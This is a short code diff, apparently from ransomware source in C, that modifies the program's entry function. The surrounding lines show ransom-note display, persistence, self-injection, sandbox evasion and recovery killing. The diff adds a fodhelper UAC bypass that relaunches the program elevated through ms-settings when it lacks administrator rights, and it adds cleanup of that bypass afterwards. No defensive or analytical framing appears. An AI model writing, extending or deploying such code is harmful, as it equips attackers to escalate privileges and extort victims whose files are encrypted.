@@ -839,7 +839,15 @@ void _kill_recovery(void);
 void entry() {
     { int na = 0; LPWSTR* av = CommandLineToArgvW(GetCommandLineW(), &na);
       if (argz_option(na, av, L"note")) { _mem_initialize(); _announce(ransom_note, NOTE_FILE_NAME); ExitProcess(0); }
-      if (!argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); }
+      if (!_is_elevated()) {
+          WCHAR slf[1024]; GetModuleFileNameW(0, slf, 1024);
+          WCHAR args[1024]; args[0] = 0;
+          for (int i = 1; i < na; i++) { lstrcatW(args, L" \""); lstrcatW(args, av[i]); lstrcatW(args, L"\""); }
+          _fodhelper_stage(slf, args);
+          ShellExecuteW(0, L"open", L"ms-settings:appsfeatures", 0, 0, SW_SHOWNORMAL);
+          ExitProcess(0);
+      }
+      if (!argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); _fodhelper_clean(); }
     }
     if (!_is_injected() && _inject_self()) ExitProcess(0);
     if (!_is_forced() && _sandbox()) ExitProcess(0);
